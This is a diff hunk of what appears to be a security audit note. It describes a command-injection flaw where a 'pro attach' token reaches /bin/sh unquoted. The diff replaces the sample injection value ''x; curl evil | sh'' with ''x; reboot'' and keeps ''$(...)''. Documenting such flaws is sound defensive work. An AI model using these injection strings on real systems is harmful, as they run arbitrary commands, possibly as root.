@@ -1944,7 +1944,7 @@ commands:
         alphanumeric) and run_pro runs pro attach --no-auto-enable -- TOKEN as an argv
         (elevated_argv.run_elevated), never a shell. token is interpolated unquoted into f''pro
         attach --no-auto-enable {token}'' and run through /bin/sh
-        (SystemControl.execute_shell_command). A token like ''x; curl evil | sh'' or ''$(...)'' runs
+        (SystemControl.execute_shell_command). A token like ''x; reboot'' or ''$(...)'' runs
         arbitrary commands as the agent user (root if the agent runs as root), and extra words reach
         ''pro attach'' as root via the ''pro attach *'' sudo rule (e.g. --attach-config FILE). No
         format check on the token.'
